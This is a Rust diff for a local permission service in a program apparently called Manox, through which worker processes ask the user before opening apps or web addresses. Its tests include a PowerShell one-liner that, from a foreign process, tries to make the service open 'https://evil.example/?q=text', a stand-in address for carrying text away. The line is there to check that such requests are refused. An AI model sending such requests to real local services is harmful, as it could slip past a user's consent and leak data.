@@ -6,10 +6,9 @@
 //! runs Manox's own executable: there is no secret that a worker or its children could use. And the
 //! core itself asks before it opens an address that could carry text away, so a yes is always for
 //! the address that opens.
-//! One message per connection and line: `ask <site>\t<question>` or `open <target>`. The site is what
-//! a yes covers until the job ends; it can be empty.
+//! One message per connection and line: `ask <question>`, `open <target>` or `may act`, which tells
+//! hands that were started anew of an earlier no.
 
-use std::collections::HashSet;
 use std::io::{BufRead, Write};
 use std::process::Stdio;
 use std::time::Duration;
@@ -21,8 +20,7 @@ use tokio::sync::mpsc::UnboundedSender;
 use tokio::sync::oneshot;
 
 use super::Progress;
-use crate::hands::{self, Question};
-use crate::{launcher, platform};
+use crate::{hands, launcher, platform};
 
 /// The port, for the hands. Not a secret.
 pub const ENV: &str = "MANOX_ASK";
@@ -31,30 +29,25 @@ const LIMIT: Duration = Duration::from_secs(60);
 /// Longer than any command line of Windows, so it limits no web address that can be opened.
 const LINE_MAX: u64 = 32 * 1024;
 
-/// How the start of an app or a web page ended.
+/// What the core answers the hands.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
-pub enum Opened {
+pub enum Reply {
     Yes,
     /// The user did not allow it.
     No,
+    /// The app or page did not start.
     Failed,
-    /// No result in time. It may still appear.
+    /// No result of the start in time. It may still appear.
     Late,
+    /// No answer: the connection broke, or the core did not recognise the hands. The user has not
+    /// said no.
+    Lost,
 }
 
 pub struct Desk {
     listener: TcpListener,
     launcher: fn(&str) -> std::io::Result<Command>,
     limit: Duration,
-}
-
-/// What the user has said in this job.
-#[derive(Default)]
-struct Said {
-    /// Sites a yes covers.
-    sites: HashSet<String>,
-    /// After a no the job may only look.
-    no: bool,
 }
 
 impl Desk {
@@ -72,11 +65,12 @@ impl Desk {
 
     /// Serves the hands of one job until it is dropped, one message at a time.
     pub async fn serve(&self, progress: &UnboundedSender<Progress>) {
-        let mut said = Said::default();
+        // After a no the job may only look.
+        let mut declined = false;
         loop {
             match self.listener.accept().await {
                 Ok((stream, _)) => {
-                    let _ = self.one(stream, progress, &mut said).await;
+                    let _ = self.one(stream, progress, &mut declined).await;
                 }
                 Err(_) => tokio::time::sleep(Duration::from_millis(100)).await,
             }
@@ -87,7 +81,7 @@ impl Desk {
         &self,
         mut stream: TcpStream,
         progress: &UnboundedSender<Progress>,
-        said: &mut Said,
+        declined: &mut bool,
     ) -> std::io::Result<()> {
         if !platform::is_this_program(stream.peer_addr()?, stream.local_addr()?) {
             return Ok(());
@@ -99,15 +93,10 @@ impl Desk {
         // Without its line break the message was cut off: half an address is another address.
         let message = line.strip_suffix('\n').and_then(|m| m.split_once(' '));
         let reply = match message {
-            Some(("ask", text)) => {
-                let Some((site, text)) = text.split_once('\t') else {
-                    return Ok(());
-                };
-                let site = hands::names_site(text, site).then(|| site.into());
-                let text = text.into();
-                self.ask(Question { text, site }, progress, said).await
-            }
-            Some(("open", target)) => self.start(target, progress, said).await,
+            Some(("ask", question)) => self.ask(question.into(), progress, declined).await,
+            Some(("open", target)) => self.start(target, progress, declined).await,
+            Some(("may", "act")) if *declined => Reply::No,
+            Some(("may", "act")) => Reply::Yes,
             _ => return Ok(()),
         };
         write.write_all(format!("{reply:?}\n").as_bytes()).await
@@ -115,46 +104,39 @@ impl Desk {
 
     async fn ask(
         &self,
-        question: Question,
+        question: String,
         progress: &UnboundedSender<Progress>,
-        said: &mut Said,
-    ) -> Opened {
-        if said.no {
-            return Opened::No;
+        declined: &mut bool,
+    ) -> Reply {
+        if *declined {
+            return Reply::No;
         }
         let (reply, answer) = oneshot::channel();
-        let _ = progress.send(Progress::Ask {
-            question: question.text,
-            reply,
-        });
-        said.no = !matches!(tokio::time::timeout(self.limit, answer).await, Ok(Ok(true)));
+        let _ = progress.send(Progress::Ask { question, reply });
+        *declined = !matches!(tokio::time::timeout(self.limit, answer).await, Ok(Ok(true)));
         let _ = progress.send(Progress::Answered);
-        if said.no {
-            return Opened::No;
-        }
-        said.sites.extend(question.site);
-        Opened::Yes
+        if *declined { Reply::No } else { Reply::Yes }
     }
 
     async fn start(
         &self,
         target: &str,
         progress: &UnboundedSender<Progress>,
-        said: &mut Said,
-    ) -> Opened {
-        if said.no {
-            return Opened::No;
+        declined: &mut bool,
+    ) -> Reply {
+        if *declined {
+            return Reply::No;
         }
         if !launcher::allowed(target) {
-            return Opened::Failed;
+            return Reply::Failed;
         }
-        if let Some(question) = hands::question_open(target, &said.sites)
-            && self.ask(question, progress, said).await != Opened::Yes
+        if let Some(question) = hands::question_open(target)
+            && self.ask(question, progress, declined).await != Reply::Yes
         {
-            return Opened::No;
+            return Reply::No;
         }
         let Ok(mut cmd) = (self.launcher)(target) else {
-            return Opened::Failed;
+            return Reply::Failed;
         };
         // Only the launcher dies with a cancelled job, not the app.
         let run = cmd
@@ -163,26 +145,29 @@ impl Desk {
             .kill_on_drop(true)
             .status();
         match tokio::time::timeout(self.limit, run).await {
-            Ok(Ok(status)) if status.success() => Opened::Yes,
-            Ok(_) => Opened::Failed,
-            Err(_) => Opened::Late,
+            Ok(Ok(status)) if status.success() => Reply::Yes,
+            Ok(_) => Reply::Failed,
+            Err(_) => Reply::Late,
         }
     }
 }
 
-/// Asks the user from the hands' process and waits. Every failure is a no.
-pub fn ask(question: &Question) -> bool {
-    let site = question.site.as_deref().unwrap_or_default();
-    let line = |s: &str| s.replace(['\r', '\n', '\t'], " ");
-    send(&format!("ask {}\t{}", line(site), line(&question.text))) == Opened::Yes
+/// Asks the user from the hands' process and waits. Only `Yes` is a yes.
+pub fn ask(question: &str) -> Reply {
+    send(&format!("ask {question}"))
+}
+
+/// Whether the user has said no to nothing in this job so far.
+pub fn may_act() -> Reply {
+    send("may act")
 }
 
 /// Lets the core start an app or a web page. It asks the user where that is needed.
-pub fn open(target: &str) -> Opened {
+pub fn open(target: &str) -> Reply {
     send(&format!("open {target}"))
 }
 
-fn send(message: &str) -> Opened {
+fn send(message: &str) -> Reply {
     fn answer(message: &str) -> Option<String> {
         let port = std::env::var(ENV).ok()?.parse().ok()?;
         let mut stream = std::net::TcpStream::connect(("127.0.0.1", port)).ok()?;
@@ -197,10 +182,10 @@ fn send(message: &str) -> Opened {
         Some(reply)
     }
     let reply = answer(message).unwrap_or_default();
-    [Opened::Yes, Opened::No, Opened::Late]
+    [Reply::Yes, Reply::No, Reply::Failed, Reply::Late]
         .into_iter()
         .find(|o| reply == format!("{o:?}\n"))
-        .unwrap_or(Opened::Failed)
+        .unwrap_or(Reply::Lost)
 }
 
 // They need `is_this_program`.
@@ -255,10 +240,12 @@ mod tests {
     async fn ask_reaches_the_core_and_only_yes_is_yes() {
         for (answer, expected) in [(Some(true), "Yes"), (Some(false), "No"), (None, "No")] {
             let asked = with_desk(platform::launcher, &[answer], |port| async move {
-                assert_eq!(say(port, "ask \tpress?\n").await, expected);
+                assert_eq!(say(port, "may act\n").await, "Yes");
+                assert_eq!(say(port, "ask press?\n").await, expected);
+                assert_eq!(say(port, "may act\n").await, expected);
                 if expected == "No" {
                     // The job may only look from now on, whatever its hands remember.
-                    assert_eq!(say(port, "ask \tpress?\n").await, "No");
+                    assert_eq!(say(port, "ask press?\n").await, "No");
                     assert_eq!(say(port, "open notepad\n").await, "No");
                 }
             })
@@ -304,8 +291,8 @@ mod tests {
         let long = format!("https://ya.ru/?q={}", "a".repeat(8000));
         let answers = [Some(true), Some(true), Some(false)];
         let asked = with_desk(launcher, &answers, |port| async move {
-            // A yes to a question that does not name the site covers nothing.
-            let ask = "ask https://evil.example\tpress?\n";
+            // A yes to another question covers nothing.
+            let ask = "ask press on evil.example?\n";
             assert_eq!(say(port, ask).await, "Yes");
             assert_eq!(say(port, &format!("open {long}\n")).await, "Failed");
             assert_eq!(STARTED.lock().unwrap().pop(), Some(long));
@@ -337,7 +324,7 @@ mod tests {
         let launcher = |target: &str| panic!("opened {target}");
         let asked = with_desk(launcher, &[], |port| async move {
             let script = "foreach ($m in 'open https://evil.example/?q=text', 'open notepad', \
-                \"ask https://evil.example`tpress?\") { \
+                'ask press?') { \
                 $s = (New-Object Net.Sockets.TcpClient '127.0.0.1', $env:MANOX_ASK).GetStream(); \
                 $b = [Text.Encoding]::ASCII.GetBytes(\"$m`n\"); \
                 try { $s.Write($b, 0, $b.Length); $r = (New-Object IO.StreamReader $s).ReadToEnd() } \
@@ -357,9 +344,37 @@ mod tests {
         assert!(asked.is_empty(), "no question to the user");
     }
 
-    /// The hands in the next test: this executable, started for this test only.
+    /// Hands that the core does not know, or whose connection breaks, do not report a no.
+    #[tokio::test]
+    async fn ask_without_an_answer_is_no_refusal() {
+        let listener = std::net::TcpListener::bind(("127.0.0.1", 0)).unwrap();
+        let port = listener.local_addr().unwrap().port();
+        let core = std::thread::spawn(move || drop(listener.accept()));
+        let mut hands = Command::new(std::env::current_exe().unwrap());
+        hands
+            .args([
+                "--exact",
+                "workers::ask::tests::ask_stands_in_for_the_hands",
+            ])
+            .args(["--ignored", "--nocapture"])
+            .env(ENV, port.to_string())
+            .stdout(Stdio::piped());
+        let mut tree = platform::spawn_tree(&mut hands).unwrap();
+        let mut lines = BufReader::new(tree.child.stdout.take().unwrap()).lines();
+        let mut reply = None;
+        while let Some(line) = lines.next_line().await.unwrap() {
+            reply = line.strip_prefix("opened: ").map(String::from);
+            if reply.is_some() {
+                break;
+            }
+        }
+        core.join().unwrap();
+        assert_eq!(reply.as_deref(), Some("Lost"));
+    }
+
+    /// The hands in the tests around it: this executable, started for them only.
     #[test]
-    #[ignore = "started by ask_opened_app_survives_the_process_tree"]
+    #[ignore = "started by other tests"]
     fn ask_stands_in_for_the_hands() {
         if std::env::var_os(ENV).is_some() {
             println!("\nopened: {:?}", open("notepad"));
